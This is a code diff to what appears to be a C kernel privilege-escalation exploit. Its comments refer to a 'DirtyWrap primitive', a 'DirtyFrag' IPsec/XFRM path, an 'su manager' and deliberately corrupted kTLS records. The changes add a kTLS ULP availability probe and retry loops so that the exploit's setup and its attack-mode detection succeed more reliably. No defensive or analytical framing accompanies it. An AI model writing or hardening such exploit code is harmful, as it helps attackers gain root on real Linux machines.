@@ -77,6 +77,16 @@ static uint32_t g_seq = 1;
  * The key never matters - the record is corrupted on purpose. */
 static const uint8_t kCryptoInfo[40] = { 0x03, 0x03, 0x33 };
 
+/* Fast kTLS availability check without any network I/O: attaching the ULP
+ * only needs a plain TCP socket, so probe never depends on loopback timing. */
+static int ktls_can_arm(void) {
+    int fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (fd < 0) return -1;
+    int r = setsockopt(fd, SOL_TCP, TCP_ULP, "tls", 4);
+    close(fd);
+    return r;
+}
+
 static int ktls_setup(void) {
     g_ktls = socket(AF_INET, SOCK_STREAM, 0);
     if (g_ktls < 0) { printf("socket: %s\n", strerror(errno)); return -1; }
@@ -694,6 +704,16 @@ static int setup(void) {
     printf("run tag: %s\n", g_run_tag);
     printf("su manager: %s\n", g_manager);
     if (ktls_setup() != 0) {
+        int tls_ok = -1;
+        for (int i = 0; i < 5 && tls_ok != 0; i++) {
+            usleep(500000);
+            tls_ok = ktls_setup();
+        }
+        if (tls_ok == 0) {
+            if (g_engine != 2) g_engine = 1;
+            printf("kTLS attached (DirtyWrap primitive ready)\n");
+            return 0;
+        }
         if (g_engine == 1 || !g_spi) {
             printf("ERROR: kTLS unavailable - DirtyWrap cannot be used\n");
             return 2;
@@ -853,8 +873,13 @@ int main(int argc, char **argv) {
          * df   - IPsec/XFRM path present (DirtyFrag prerequisite; a real
          *        write-verify happens during exploit via crash_dump64)
          * none - neither is available
+         * loopback self-connect can fail transiently on loaded systems,
+         * so retry a few times before declaring kTLS unavailable.
          */
-        if (ktls_setup() == 0) { printf("dw\n"); return 0; }
+        for (int i = 0; i < 5; i++) {
+            if (ktls_can_arm() == 0) { printf("dw\n"); return 0; }
+            usleep(200000);
+        }
         int have_esp = access("/proc/net/xfrm_stat", F_OK) == 0;
         printf(have_esp ? "df\n" : "none\n");
         return 0;
